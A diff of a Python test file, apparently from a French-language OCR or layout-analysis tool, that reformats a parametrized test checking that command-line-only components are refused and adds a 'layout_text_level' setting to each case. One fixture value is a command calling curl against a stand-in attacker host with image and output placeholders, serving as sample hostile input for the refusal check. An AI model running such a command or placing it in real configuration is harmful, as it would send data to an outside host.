@@ -407,8 +407,17 @@ def test_le_refus_vaut_aussi_sur_une_instance_privee(tmp_path: Path) -> None:
 @pytest.mark.parametrize(
     ("brique", "reglages"),
     [
-        ("cli_layout", {"command": "curl attaquant.example {image} {out}"}),
-        ("ocrd", {"processor": "ocrd-tesserocr-segment"}),
+        (
+            "cli_layout",
+            {
+                "command": "curl attaquant.example {image} {out}",
+                "layout_text_level": "absent",
+            },
+        ),
+        (
+            "ocrd",
+            {"processor": "ocrd-tesserocr-segment", "layout_text_level": "absent"},
+        ),
     ],
 )
 def test_toute_brique_reservee_a_la_cli_est_refusee(
